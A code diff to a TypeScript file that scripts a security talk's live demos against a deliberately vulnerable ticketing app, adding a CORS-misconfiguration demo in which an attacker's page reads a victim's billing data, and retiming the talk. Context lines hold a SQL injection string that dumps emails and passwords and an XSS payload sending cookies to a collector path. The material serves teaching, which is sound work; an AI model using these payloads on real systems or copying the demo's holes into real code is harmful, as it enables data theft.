@@ -10,6 +10,20 @@ import { actTitles, stepScenes } from './steps.tsx';
 // The attacks here are the same ones server/src/steps.test.ts checks.
 // ---------------------------------------------------------------------------------------------
 
+const demoCors = ticketboxScene(
+  'demo-1',
+  'Demo: a prize for Alice',
+  {
+    step: 1,
+    who: { a: 'Alice', b: 'Alice, on another site' },
+    moves: [
+      signIn.alice('a'),
+      { label: 'Visit the prize page', pane: 'b', path: '/eve/site', site: 'eve' },
+    ],
+  },
+  'Alice signs in to Ticketbox, as she does every day. Later, in another tab, she opens a link to a prize page. It is Eve\'s site, on a different address. The page asks Ticketbox for "your tickets", and Alice\'s browser sends her cookie with the request. Ticketbox answers, and because it echoes back any origin with credentials allowed, Eve\'s page can read the answer: Alice\'s billing ticket, card ending 8842, her phone number. Behind the scenes: the request from Eve\'s origin, and the same tickets in Eve\'s collector. Flip the switch to "fixed" and visit the prize page again: Alice\'s browser still sends the request, but Ticketbox no longer says Eve\'s site may read it, so the browser keeps the answer from her. "Sorry, you are not eligible this time."',
+);
+
 const SQLI = "' UNION SELECT email, password FROM users --";
 const XSS = `<img src=x onerror="new Image().src='/eve/collect?c='+document.cookie">`;
 
@@ -87,7 +101,7 @@ const demoAssistant = ticketboxScene(
 
 const everything: Scene[] = [
   ...Object.values(openingScenes),
-  actTitles[1], stepScenes[1], stepScenes[2],
+  actTitles[1], stepScenes[1], demoCors, stepScenes[2],
   actTitles[2], stepScenes[3], demoInjection, stepScenes[4], demoXss, stepScenes[5], demoAccess, stepScenes[6], stepScenes[7],
   actTitles[3], stepScenes[8], demoAssistant, stepScenes[9], stepScenes[10],
   ...Object.values(closingScenes),
@@ -112,39 +126,39 @@ function retell(id: string, notes: Record<number, string>): Scene {
 }
 
 const opening = ['open-title', 'open-hook', 'open-cost', 'open-door', 'open-race', 'open-ai', 'open-bio', 'open-plan'].map(pick);
-const actOne = ['act-1', 'step-1', 'step-2'].map(pick);
+const actOne = ['act-1', 'step-1', 'demo-1', 'step-2'].map(pick);
 const actThree = ['act-3', 'step-8', 'demo-8', 'step-9', 'step-10'].map(pick);
 const closing = ['close-checklist', 'close-case', 'close-thanks'].map(pick);
 
-/** Forty-five minutes: three live demos (3, 4 and 8), with step 5 told on its slide. */
+/** Forty-five minutes: four live demos (1, 3, 4 and 8), with step 5 told on its slide. */
 const short: Scene[] = [
   // 0:00 Title, hook, the numbers, who I am, the plan.
   ...opening,
-  // 8:00 Monday morning.
+  // 8:00 Monday morning, with demo 1 by 9:00.
   ...actOne,
-  // 14:00 The code. Demo 3 by 16:00, demo 4 by 22:00. Start step 6 by 28:00 whatever happens.
+  // 16:00 The code. Demo 3 by 18:00, demo 4 by 23:00. Start step 6 by 29:00 whatever happens.
   pick('act-2'), pick('step-3'), pick('demo-3'), pick('step-4'), pick('demo-4'),
   retell('step-5', {
     0: 'Step 5: access control. Number one on the OWASP list. In Ticketbox, Eve is a customer. Change the number in the address bar and she reads Alice\'s billing ticket, card ending 8842. And an export route the old mobile app used has no check at all: every user, every ticket.',
   }),
   pick('step-6'), pick('step-7'),
-  // 32:00 The new doors, with demo 8 by 33:00.
+  // 33:00 The new doors, with demo 8 by 34:00.
   ...actThree,
   // 41:00 Start this by 41:00 whatever happens.
   ...closing,
 ];
 
-/** Fifty-eight minutes of talk and a couple for questions: everything, with all four demos. */
+/** Fifty-nine minutes of talk: everything, with all five demos. */
 const long: Scene[] = [
   // 0:00 Title, hook, the numbers, who I am, the plan.
   ...opening,
-  // 9:00 Monday morning.
+  // 9:00 Monday morning, with demo 1 by 10:00.
   ...actOne,
-  // 16:00 The code, with three demos. Start step 6 by 38:00 whatever happens.
+  // 18:00 The code, with three demos. Start step 6 by 39:00 whatever happens.
   pick('act-2'), pick('step-3'), pick('demo-3'), pick('step-4'), pick('demo-4'), pick('step-5'), pick('demo-5'), pick('step-6'), pick('step-7'),
-  // 43:00 The new doors, with demo 8 by 44:00.
+  // 44:00 The new doors, with demo 8 by 45:00.
   ...actThree,
-  // 54:00 Start this by 54:00 whatever happens.
+  // 55:00 Start this by 55:00 whatever happens.
   ...closing,
 ];
 
@@ -155,15 +169,15 @@ export type Talk = keyof typeof talks;
 export const sections: Record<Talk, OutlineSection[]> = {
   '45': [
     { title: 'Opening', start: 'open-title', minutes: 8 },
-    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 6 },
-    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 18 },
-    { title: 'Act 3: Watch the new doors', start: 'act-3', minutes: 9 },
+    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 8 },
+    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 17 },
+    { title: 'Act 3: Watch the new doors', start: 'act-3', minutes: 8 },
     { title: 'Take-home', start: 'close-checklist', minutes: 4 },
   ],
   '60': [
     { title: 'Opening', start: 'open-title', minutes: 9 },
-    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 7 },
-    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 27 },
+    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 9 },
+    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 26 },
     { title: 'Act 3: Watch the new doors', start: 'act-3', minutes: 11 },
     { title: 'Take-home', start: 'close-checklist', minutes: 4 },
   ],
